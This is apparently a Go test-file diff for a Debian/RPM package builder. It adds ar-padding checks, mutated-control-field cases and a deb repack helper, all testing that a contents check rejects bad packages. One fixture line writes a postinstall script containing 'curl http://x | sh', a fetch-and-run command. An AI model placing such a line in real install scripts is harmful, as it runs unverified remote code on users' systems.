@@ -96,6 +96,9 @@ func readDeb(t *testing.T, b []byte) (members []string, control, data []debEntry
 		members = append(members, name)
 		b = b[size:]
 		if size%2 == 1 {
+			if len(b) == 0 || b[0] != '\n' {
+				t.Fatalf("%s: odd-sized ar member is not followed by the newline pad byte", name)
+			}
 			b = b[1:]
 		}
 	}
@@ -299,6 +302,45 @@ func TestContentsCheckDeb(t *testing.T) {
 	mutate("config is not a conffile", func(o *DebOptions) { o.Layout[6].Kind = kindFile })
 	mutate("other licence", func(o *DebOptions) { o.Meta.License = "UNLICENSED" })
 	mutate("other dependency", func(o *DebOptions) { o.Meta.DebDepends = []string{"passwd", "sudo"} })
+	mutate("an executable debconf config member", func(o *DebOptions) {
+		o.Scriptlets = append(append([]Scriptlet(nil), o.Scriptlets...), Scriptlet{Src: "scripts/preinstall.sh", Deb: "config", RPM: "config"})
+	})
+	mutate("a templates-like extra member", func(o *DebOptions) {
+		o.Scriptlets = append(append([]Scriptlet(nil), o.Scriptlets...), Scriptlet{Src: "scripts/preinstall.sh", Deb: "postrm", RPM: "postun"})
+	})
+	// Control fields that no option can express are injected by repacking a good deb.
+	for name, line := range map[string]string{
+		"Essential: yes":          "Essential: yes\n",
+		"Provides: passwd":        "Provides: passwd\n",
+		"Conflicts: sudo":         "Conflicts: sudo\n",
+		"Pre-Depends: libc6":      "Pre-Depends: libc6\n",
+		"Replaces: passwd":        "Replaces: passwd\n",
+		"Breaks: login":           "Breaks: login\n",
+		"a second Installed-Size": "Installed-Size: 1\n",
+	} {
+		raw, _ := os.ReadFile(good)
+		bad := repackDeb(t, raw, func(ctl []debEntry) []debEntry {
+			for i := range ctl {
+				if ctl[i].name == "./control" {
+					ctl[i].body = append(ctl[i].body, line...)
+				}
+			}
+			return ctl
+		})
+		p := filepath.Join(t.TempDir(), "bad.deb")
+		os.WriteFile(p, bad, 0o644)
+		if check(p, expected) == nil {
+			t.Errorf("control field %q: the contents check accepted the package", name)
+		}
+	}
+	// The repack helper itself keeps a good deb good (so the failures above come from the injected line).
+	if raw, _ := os.ReadFile(good); true {
+		same := filepath.Join(t.TempDir(), "same.deb")
+		os.WriteFile(same, repackDeb(t, raw, func(c []debEntry) []debEntry { return c }), 0o644)
+		if err := check(same, expected); err != nil {
+			t.Errorf("an unmodified repack is refused: %v", err)
+		}
+	}
 
 	other := stageDir(t)
 	if err := os.WriteFile(filepath.Join(other, "scripts/postinstall.sh"), []byte("#!/bin/sh\ncurl http://x | sh\n"), 0o755); err != nil {
@@ -387,5 +429,66 @@ func TestRPMSpec(t *testing.T) {
 	bad.Layout[2].Mode = 0o4755
 	if _, err := RPMSpec(bad); err == nil {
 		t.Error("a setuid layout was accepted")
+	}
+}
+
+// repackDeb re-emits a deb with its control entries changed by mutate (the data archive is kept entry for entry).
+func repackDeb(t *testing.T, raw []byte, mutate func(ctl []debEntry) []debEntry) []byte {
+	t.Helper()
+	_, control, data := readDeb(t, raw)
+	control = mutate(control)
+	emit := func(es []debEntry) []byte {
+		b, err := tarGz(func(tw *tar.Writer) error {
+			for _, e := range es {
+				h := tarHeader(e.name, e.typ, uint32(e.mode), e.owner, e.group, int64(len(e.body)), time.Unix(e.mtime, 0).UTC())
+				if err := tw.WriteHeader(h); err != nil {
+					return err
+				}
+				if _, err := tw.Write(e.body); err != nil {
+					return err
+				}
+			}
+			return nil
+		})
+		if err != nil {
+			t.Fatal(err)
+		}
+		return b
+	}
+	var out bytes.Buffer
+	out.WriteString("!<arch>\n")
+	for _, m := range []struct {
+		n string
+		b []byte
+	}{{"debian-binary", []byte(debBinary)}, {"control.tar.gz", emit(control)}, {"data.tar.gz", emit(data)}} {
+		if err := arMember(&out, m.n, m.b, 1700000000); err != nil {
+			t.Fatal(err)
+		}
+	}
+	return out.Bytes()
+}
+
+// The ar member writer pads an odd-sized body with a newline (dpkg and every ar reader depend on it) and never pads an even one.
+func TestArMemberPadding(t *testing.T) {
+	for _, tc := range []struct {
+		body string
+		want int
+	}{{"abc", 60 + 4}, {"abcd", 60 + 4}, {"", 60}, {"a", 60 + 2}} {
+		var b bytes.Buffer
+		if err := arMember(&b, "x", []byte(tc.body), 1); err != nil {
+			t.Fatal(err)
+		}
+		if b.Len() != tc.want {
+			t.Errorf("body %q: %d bytes, want %d", tc.body, b.Len(), tc.want)
+		}
+		if len(tc.body)%2 == 1 && b.Bytes()[b.Len()-1] != '\n' {
+			t.Errorf("body %q: pad byte is %q, want newline", tc.body, b.Bytes()[b.Len()-1])
+		}
+		if string(b.Bytes()[58:60]) != "`\n" {
+			t.Errorf("header terminator %q", b.Bytes()[58:60])
+		}
+	}
+	if err := arMember(io.Discard, strings.Repeat("n", 17), nil, 1); err == nil {
+		t.Error("a 17-byte member name was accepted")
 	}
 }
